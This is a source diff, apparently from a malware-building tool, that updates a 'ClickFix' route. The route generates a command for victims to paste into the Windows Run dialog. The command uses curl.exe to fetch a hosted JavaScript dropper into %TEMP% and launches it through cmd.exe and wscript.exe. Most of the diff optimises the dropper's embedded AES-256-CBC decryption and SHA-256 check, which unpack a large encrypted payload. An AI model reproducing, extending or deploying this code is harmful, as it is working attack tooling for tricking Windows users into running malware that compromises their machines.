@@ -151,11 +151,13 @@ func jsDropperArtifact(jsStem string, payload *pinnedPayload) (body string, err 
 
 // routeBCommand is the route-(b) ClickFix Install command: it fetches the
 // hosted standalone JS Dropper with the battery-validated curl.exe fetcher,
-// then starts it through Windows Script Host (wscript.exe, GUI subsystem, no
-// console). No unvalidated downloader rides along.
+// then starts it through Windows Script Host (wscript.exe, GUI subsystem) via
+// cmd.exe /c so the chained fetch && run works from the Win+R Run dialog; the
+// launcher cmd console stays open while the chain runs. No unvalidated
+// downloader rides along.
 func routeBCommand(base, jsName string) string {
 	path := "%TEMP%\\" + jsName
-	return `curl.exe -fsSL -o "` + path + `" "` + base + `/` + jsName +
+	return `cmd.exe /c curl.exe -fsSL -o "` + path + `" "` + base + `/` + jsName +
 		`" && wscript.exe "` + path + `"`
 }
 
@@ -312,7 +314,7 @@ const dropperLauncher = `(function () {
     return r & 0xff;
   }
   function rotl8(x, n) { return ((x << n) | (x >> (8 - n))) & 0xff; }
-  var SBOX = [], INV_SBOX = [];
+  var SBOX = [], INV_SBOX = [], MUL9 = [], MUL11 = [], MUL13 = [], MUL14 = [];
   (function () {
     var i, inv, x;
     for (i = 0; i < 256; i++) {
@@ -321,61 +323,112 @@ const dropperLauncher = `(function () {
       SBOX[i] = (inv ^ rotl8(x, 1) ^ rotl8(x, 2) ^ rotl8(x, 3) ^ rotl8(x, 4) ^ 0x63) & 0xff;
     }
     for (i = 0; i < 256; i++) INV_SBOX[SBOX[i]] = i;
+    for (i = 0; i < 256; i++) {
+      MUL9[i] = gfMul(i, 0x09);
+      MUL11[i] = gfMul(i, 0x0b);
+      MUL13[i] = gfMul(i, 0x0d);
+      MUL14[i] = gfMul(i, 0x0e);
+    }
   })();
 
   function expandKey(key) {
-    var nk = 8, nr = 14, total = 4 * (nr + 1);
-    var w = [], i, p, t;
+    var totalWords = 60, w = [], i, pi, p, tmp, t0, t1, t2, t3;
     var RCON = [1, 2, 4, 8, 16, 32, 64];
-    for (i = 0; i < nk; i++) {
-      w[i] = [key[4 * i] & 0xff, key[4 * i + 1] & 0xff, key[4 * i + 2] & 0xff, key[4 * i + 3] & 0xff];
+    for (i = 0; i < 8; i++) {
+      w[4 * i] = key[4 * i] & 0xff;
+      w[4 * i + 1] = key[4 * i + 1] & 0xff;
+      w[4 * i + 2] = key[4 * i + 2] & 0xff;
+      w[4 * i + 3] = key[4 * i + 3] & 0xff;
     }
-    for (i = nk; i < total; i++) {
-      t = [w[i - 1][0], w[i - 1][1], w[i - 1][2], w[i - 1][3]];
-      if (i % nk === 0) {
-        t = [SBOX[t[1]] ^ RCON[(i / nk) - 1], SBOX[t[2]], SBOX[t[3]], SBOX[t[0]]];
-      } else if (i % nk === 4) {
-        t = [SBOX[t[0]], SBOX[t[1]], SBOX[t[2]], SBOX[t[3]]];
+    for (i = 8; i < totalWords; i++) {
+      pi = 4 * (i - 1);
+      t0 = w[pi]; t1 = w[pi + 1]; t2 = w[pi + 2]; t3 = w[pi + 3];
+      if (i % 8 === 0) {
+        tmp = t0;
+        t0 = SBOX[t1] ^ RCON[(i / 8) - 1];
+        t1 = SBOX[t2]; t2 = SBOX[t3]; t3 = SBOX[tmp];
+      } else if (i % 8 === 4) {
+        t0 = SBOX[t0]; t1 = SBOX[t1]; t2 = SBOX[t2]; t3 = SBOX[t3];
       }
-      p = w[i - nk];
-      w[i] = [p[0] ^ t[0], p[1] ^ t[1], p[2] ^ t[2], p[3] ^ t[3]];
+      p = 4 * (i - 8);
+      w[4 * i] = w[p] ^ t0;
+      w[4 * i + 1] = w[p + 1] ^ t1;
+      w[4 * i + 2] = w[p + 2] ^ t2;
+      w[4 * i + 3] = w[p + 3] ^ t3;
     }
     return w;
   }
-  function addRoundKey(s, w, round) {
-    var c, word;
-    for (c = 0; c < 4; c++) {
-      word = w[round * 4 + c];
-      s[4 * c] ^= word[0]; s[4 * c + 1] ^= word[1]; s[4 * c + 2] ^= word[2]; s[4 * c + 3] ^= word[3];
-    }
+  function packWord(bytes, off) {
+    return ((bytes[off] << 24) | (bytes[off + 1] << 16) | (bytes[off + 2] << 8) | bytes[off + 3]);
   }
-  function invShiftRows(s) {
-    var t = s.slice(0), c, r;
-    for (c = 0; c < 4; c++) {
-      for (r = 0; r < 4; r++) {
-        s[4 * c + r] = t[4 * ((c - r + 4) % 4) + r];
-      }
-    }
+  function invMixWord(word) {
+    var a = (word >>> 24) & 255, b = (word >>> 16) & 255, cc = (word >>> 8) & 255, d = word & 255;
+    return ((MUL14[a] ^ MUL11[b] ^ MUL13[cc] ^ MUL9[d]) << 24) |
+           ((MUL9[a] ^ MUL14[b] ^ MUL11[cc] ^ MUL13[d]) << 16) |
+           ((MUL13[a] ^ MUL9[b] ^ MUL14[cc] ^ MUL11[d]) << 8) |
+           (MUL11[a] ^ MUL13[b] ^ MUL9[cc] ^ MUL14[d]);
   }
-  function invSubBytes(s) { var i; for (i = 0; i < 16; i++) s[i] = INV_SBOX[s[i]]; }
-  function invMixColumns(s) {
-    var c, a, b, cc, d;
-    for (c = 0; c < 4; c++) {
-      a = s[4 * c]; b = s[4 * c + 1]; cc = s[4 * c + 2]; d = s[4 * c + 3];
-      s[4 * c] = gfMul(a, 0x0e) ^ gfMul(b, 0x0b) ^ gfMul(cc, 0x0d) ^ gfMul(d, 0x09);
-      s[4 * c + 1] = gfMul(a, 0x09) ^ gfMul(b, 0x0e) ^ gfMul(cc, 0x0b) ^ gfMul(d, 0x0d);
-      s[4 * c + 2] = gfMul(a, 0x0d) ^ gfMul(b, 0x09) ^ gfMul(cc, 0x0e) ^ gfMul(d, 0x0b);
-      s[4 * c + 3] = gfMul(a, 0x0b) ^ gfMul(b, 0x0d) ^ gfMul(cc, 0x09) ^ gfMul(d, 0x0e);
+  var T0 = [], T1 = [], T2 = [], T3 = [];
+  (function () {
+    var i, x;
+    for (i = 0; i < 256; i++) {
+      x = INV_SBOX[i];
+      T0[i] = ((MUL14[x] << 24) | (MUL9[x] << 16) | (MUL13[x] << 8) | MUL11[x]);
+      T1[i] = ((MUL11[x] << 24) | (MUL14[x] << 16) | (MUL9[x] << 8) | MUL13[x]);
+      T2[i] = ((MUL13[x] << 24) | (MUL11[x] << 16) | (MUL14[x] << 8) | MUL9[x]);
+      T3[i] = ((MUL9[x] << 24) | (MUL13[x] << 16) | (MUL11[x] << 8) | MUL14[x]);
     }
-  }
-  function decryptBlock(input, w) {
-    var s = input.slice(0), r;
-    addRoundKey(s, w, 14);
+  })();
+  function decryptBlockInto(ct, off, dw, prevOff, iv) {
+    var k14 = 56, r, o, n0, n1, n2, n3;
+    var s0 = packWord(ct, off) ^ dw[k14];
+    var s1 = packWord(ct, off + 4) ^ dw[k14 + 1];
+    var s2 = packWord(ct, off + 8) ^ dw[k14 + 2];
+    var s3 = packWord(ct, off + 12) ^ dw[k14 + 3];
     for (r = 13; r >= 1; r--) {
-      invShiftRows(s); invSubBytes(s); addRoundKey(s, w, r); invMixColumns(s);
+      o = 4 * r;
+      n0 = T0[s0 >>> 24] ^ T1[(s3 >>> 16) & 255] ^ T2[(s2 >>> 8) & 255] ^ T3[s1 & 255] ^ dw[o];
+      n1 = T0[s1 >>> 24] ^ T1[(s0 >>> 16) & 255] ^ T2[(s3 >>> 8) & 255] ^ T3[s2 & 255] ^ dw[o + 1];
+      n2 = T0[s2 >>> 24] ^ T1[(s1 >>> 16) & 255] ^ T2[(s0 >>> 8) & 255] ^ T3[s3 & 255] ^ dw[o + 2];
+      n3 = T0[s3 >>> 24] ^ T1[(s2 >>> 16) & 255] ^ T2[(s1 >>> 8) & 255] ^ T3[s0 & 255] ^ dw[o + 3];
+      s0 = n0; s1 = n1; s2 = n2; s3 = n3;
     }
-    invShiftRows(s); invSubBytes(s); addRoundKey(s, w, 0);
-    return s;
+    var p0 = prevOff >= 0 ? ct[prevOff] : iv[0];
+    var p1 = prevOff >= 0 ? ct[prevOff + 1] : iv[1];
+    var p2 = prevOff >= 0 ? ct[prevOff + 2] : iv[2];
+    var p3 = prevOff >= 0 ? ct[prevOff + 3] : iv[3];
+    var p4 = prevOff >= 0 ? ct[prevOff + 4] : iv[4];
+    var p5 = prevOff >= 0 ? ct[prevOff + 5] : iv[5];
+    var p6 = prevOff >= 0 ? ct[prevOff + 6] : iv[6];
+    var p7 = prevOff >= 0 ? ct[prevOff + 7] : iv[7];
+    var p8 = prevOff >= 0 ? ct[prevOff + 8] : iv[8];
+    var p9 = prevOff >= 0 ? ct[prevOff + 9] : iv[9];
+    var p10 = prevOff >= 0 ? ct[prevOff + 10] : iv[10];
+    var p11 = prevOff >= 0 ? ct[prevOff + 11] : iv[11];
+    var p12 = prevOff >= 0 ? ct[prevOff + 12] : iv[12];
+    var p13 = prevOff >= 0 ? ct[prevOff + 13] : iv[13];
+    var p14 = prevOff >= 0 ? ct[prevOff + 14] : iv[14];
+    var p15 = prevOff >= 0 ? ct[prevOff + 15] : iv[15];
+    var k = dw[0];
+    ct[off] = (INV_SBOX[s0 >>> 24] ^ ((k >>> 24) & 255) ^ p0) & 255;
+    ct[off + 1] = (INV_SBOX[(s3 >>> 16) & 255] ^ ((k >>> 16) & 255) ^ p1) & 255;
+    ct[off + 2] = (INV_SBOX[(s2 >>> 8) & 255] ^ ((k >>> 8) & 255) ^ p2) & 255;
+    ct[off + 3] = (INV_SBOX[s1 & 255] ^ (k & 255) ^ p3) & 255;
+    k = dw[1];
+    ct[off + 4] = (INV_SBOX[s1 >>> 24] ^ ((k >>> 24) & 255) ^ p4) & 255;
+    ct[off + 5] = (INV_SBOX[(s0 >>> 16) & 255] ^ ((k >>> 16) & 255) ^ p5) & 255;
+    ct[off + 6] = (INV_SBOX[(s3 >>> 8) & 255] ^ ((k >>> 8) & 255) ^ p6) & 255;
+    ct[off + 7] = (INV_SBOX[s2 & 255] ^ (k & 255) ^ p7) & 255;
+    k = dw[2];
+    ct[off + 8] = (INV_SBOX[s2 >>> 24] ^ ((k >>> 24) & 255) ^ p8) & 255;
+    ct[off + 9] = (INV_SBOX[(s1 >>> 16) & 255] ^ ((k >>> 16) & 255) ^ p9) & 255;
+    ct[off + 10] = (INV_SBOX[(s0 >>> 8) & 255] ^ ((k >>> 8) & 255) ^ p10) & 255;
+    ct[off + 11] = (INV_SBOX[s3 & 255] ^ (k & 255) ^ p11) & 255;
+    k = dw[3];
+    ct[off + 12] = (INV_SBOX[s3 >>> 24] ^ ((k >>> 24) & 255) ^ p12) & 255;
+    ct[off + 13] = (INV_SBOX[(s2 >>> 16) & 255] ^ ((k >>> 16) & 255) ^ p13) & 255;
+    ct[off + 14] = (INV_SBOX[(s1 >>> 8) & 255] ^ ((k >>> 8) & 255) ^ p14) & 255;
+    ct[off + 15] = (INV_SBOX[s0 & 255] ^ (k & 255) ^ p15) & 255;
   }
   function hexBytes(hex) {
     var out = [], i;
@@ -391,37 +444,47 @@ const dropperLauncher = `(function () {
     return -1;
   }
   function b64bytes(s) {
-    var v = [], i, c, out = [], n0, n1, n2, n3;
-    for (i = 0; i < s.length; i++) {
-      c = s.charCodeAt(i);
-      if (c === 61) break;
-      c = b64val(c);
-      if (c >= 0) v.push(c);
-    }
-    for (i = 0; i < v.length; i += 4) {
-      n0 = v[i]; n1 = v[i + 1] || 0; n2 = v[i + 2] || 0; n3 = v[i + 3] || 0;
-      out.push((((n0 << 2) | (n1 >> 4)) & 0xff));
-      if (i + 2 < v.length) out.push(((n1 << 4) & 0xff) | (n2 >> 2));
-      if (i + 3 < v.length) out.push((((n2 & 3) << 6) | n3) & 0xff);
+    // Strict base64: an invalid character returns [] so decrypt/hash abort.
+    var out = [], i, c0, c1, v0, v1, v2, v3;
+    for (i = 0; i < s.length; i += 4) {
+      c0 = s.charCodeAt(i);
+      if (c0 === 61) break;
+      v0 = b64val(c0);
+      if (v0 < 0) return [];
+      c1 = s.charCodeAt(i + 1);
+      if (c1 === 61) { out.push((v0 << 2) & 255); break; }
+      v1 = b64val(c1); if (v1 < 0) return [];
+      out.push(((v0 << 2) | (v1 >> 4)) & 255);
+      c0 = s.charCodeAt(i + 2);
+      if (c0 === 61) break;
+      v2 = b64val(c0); if (v2 < 0) return [];
+      out.push(((v1 << 4) & 255) | (v2 >> 2));
+      c1 = s.charCodeAt(i + 3);
+      if (c1 === 61) break;
+      v3 = b64val(c1); if (v3 < 0) return [];
+      out.push((((v2 & 3) << 6) | v3) & 255);
     }
     return out;
   }
+  // aesCBCDecrypt decrypts ct in place (caller-owned temp ciphertext buffer).
   function aesCBCDecrypt(key, iv, ct) {
     if (ct.length === 0 || ct.length % 16 !== 0) return null;
-    var w = expandKey(key), out = [], off, block, dec, i, prev = iv.slice(0);
-    for (off = 0; off < ct.length; off += 16) {
-      block = ct.slice(off, off + 16);
-      dec = decryptBlock(block, w);
-      for (i = 0; i < 16; i++) out.push((dec[i] ^ prev[i]) & 0xff);
-      prev = block;
+    var kb = expandKey(key), dw = [], wi, off, i, round, raw;
+    for (wi = 0; wi < 60; wi++) {
+      raw = packWord(kb, 4 * wi);
+      round = Math.floor(wi / 4);
+      dw[wi] = (round >= 1 && round <= 13) ? invMixWord(raw) : raw;
     }
-    var pad = out[out.length - 1];
+    for (off = ct.length - 16; off >= 0; off -= 16) {
+      decryptBlockInto(ct, off, dw, off > 0 ? off - 16 : -1, iv);
+    }
+    var pad = ct[ct.length - 1];
     if (pad < 1 || pad > 16) return null;
-    for (i = out.length - pad; i < out.length; i++) {
-      if (out[i] !== pad) return null;
+    for (i = ct.length - pad; i < ct.length; i++) {
+      if (ct[i] !== pad) return null;
     }
-    out.length -= pad;
-    return out;
+    ct.length -= pad;
+    return ct;
   }
 
   function rotr(x, n) { return (x >>> n) | (x << (32 - n)); }
@@ -435,11 +498,13 @@ const dropperLauncher = `(function () {
     0x19a4c116, 0x1e376c08, 0x2748774c, 0x34b0bcb5, 0x391c0cb3, 0x4ed8aa4a, 0x5b9cca4f, 0x682e6ff3,
     0x748f82ee, 0x78a5636f, 0x84c87814, 0x8cc70208, 0x90befffa, 0xa4506ceb, 0xbef9a3f7, 0xc67178f2
   ];
+  // sha256hex appends padding to the caller array in place and restores its
+  // original length before returning, avoiding a second 13 MB copy under WSH.
   function sha256hex(bytes) {
-    var msg = bytes.slice(0), i, j, o;
+    var msg = bytes, len = bytes.length, i, j, o;
     msg.push(0x80);
     while (msg.length % 64 !== 56) msg.push(0);
-    var bitLen = bytes.length * 8;
+    var bitLen = len * 8;
     var hi = Math.floor(bitLen / 4294967296);
     var lo = bitLen % 4294967296;
     msg.push((hi >>> 24) & 255, (hi >>> 16) & 255, (hi >>> 8) & 255, hi & 255);
@@ -477,6 +542,7 @@ const dropperLauncher = `(function () {
         hex += table.charAt(byteVal >>> 4) + table.charAt(byteVal & 15);
       }
     }
+    msg.length = len;
     return hex;
   }
   function bytesString(bytes) {
